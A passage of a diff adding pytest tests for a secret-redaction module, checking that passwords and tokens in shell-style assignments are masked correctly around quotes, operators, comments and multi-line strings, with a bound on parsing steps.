+        ('DB_PASSWORD="<password>",DB_USER=app', None),
+        ('token=""#notacomment', None),
+        (f'password="{_WORD_TAIL}",user="bob"', f'password="{TAG}",user="bob"'),
+        (f'PASSWORD="{_WORD_TAIL}",', f'PASSWORD="{TAG}",'),
+        (f"DB_PASSWORD='{_WORD_TAIL}'}}", f"DB_PASSWORD='{TAG}'}}"),
+    ],
+)
+def test_a_list_after_a_shell_value_s_closing_quote_is_not_part_of_its_word(
+    text: str, masked: str | None
+) -> None:
+    # A ``,``, ``]``, ``}`` or ``#`` right after the closing quote starts a list or a comment:
+    # the value is the quoted piece, read as it is without the shell reading.
+    assert _read_on(text)[0] == (text if masked is None else masked)
+
+
+@pytest.mark.parametrize(
+    "text,masked",
+    [
+        # CJK punctuation or a CJK blank ends the word, as it ends an unquoted value.
+        (f"DB_PASSWORD='{_WORD_TAIL}'，然后运行", f"DB_PASSWORD='{TAG}'，然后运行"),
+        (f"DB_PASSWORD='{_WORD_TAIL}'\u3000备注 x", f"DB_PASSWORD='{TAG}'\u3000备注 x"),
+        # An earlier mask glued to the value is not read into the word.
+        (f"DB_PASSWORD='ab'{TAG}", None),
+        (f"DB_PASSWORD='{_WORD_TAIL}'{TAG}", f"DB_PASSWORD='{TAG}'{TAG}"),
+        ('DB_PASSWORD="x":password=Zq8v$Lm5PxR2t', f'DB_PASSWORD="x":password={TAG}'),
+        # A mask later on the line reads as a quote left open, as the value it stands for did.
+        ("PASSWD='''cJMu'|apikey=NVTmi$'\\'", f"PASSWD='''cJMu'|apikey={TAG}'\\'"),
+    ],
+)
+def test_a_shell_word_s_neighbours_keep_their_reading(text: str, masked: str | None) -> None:
+    once = _read_on(text)[0]
+    assert once == (text if masked is None else masked)
+    assert _read_on(once)[0] == once
+    assert redact(once)[0] == once
+
+
+def test_a_string_run_on_across_lines_is_walked_once_per_line(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    from kiro_crew.security.redaction_structured import known_key
+
+    walk: Any = getattr(known_key, "_iter_shell_chars", None)
+    steps = 0
+
+    def counted(*args: Any) -> Iterator[Any]:
+        nonlocal steps
+        for step in walk(*args):
+            steps += 1
+            yield step
+
+    # A tree that reads no shell word has no walk to count: zero steps.
+    monkeypatch.setattr(known_key, "_iter_shell_chars", counted, raising=False)
+    line = "token='abcdefgh\\' '\n"
+    body = (line * (100_000 // len(line) + 1))[:100_000]
+    # Every line's string runs on to the next: a walk of 512 characters ahead per key would
+    # draw about 26 steps a character.
+    for text in (body, '"\n' + body):
+        steps = 0
+        _read_on(text)
+        assert steps <= 3 * len(text), steps
+
+
+_WALKED = 'export DB_PASSWORD="ab\\"Zq7Wm2Kp9Rt4Vx8Ns3Lc6Hb1Jd5Fg0"'
+_LATER_LINE = " -c 'one\ntwo'"
+
+
+@pytest.mark.parametrize(
+    "text,expected",
+    [
+        (_WALKED + rest, f'export DB_PASSWORD="{TAG}"' + rest)
+        for rest in (
+            # The rest of the value's own line: a comment right after each operator the walk
+            # starts at, after an opening bracket, and after a blank.
+            *(f"{op}# don't retry" for op in (";", "&&", "||", "|", "&", ")", ">", ";(", "; ")),
+            # A string opened right after ``;``, or in a word led by ``-``, runs on.
+            ";'line one\nline two'",
+            ";-c'one\ntwo'",
+            # The later line a string runs on to, after that string closes.
+            _LATER_LINE + ";# don't retry",
+            _LATER_LINE + "&&# it's fine",
+            _LATER_LINE + ";'three\nfour'",
+            _LATER_LINE + ";-c'three\nfour'",
+        )
+    ],
+)
+def test_a_shell_word_starts_after_an_operator_as_after_a_blank(text: str, expected: str) -> None:
+    assert security.redact(text, escaped_quotes=True) == expected
+    assert security.redact(expected, escaped_quotes=True) == expected
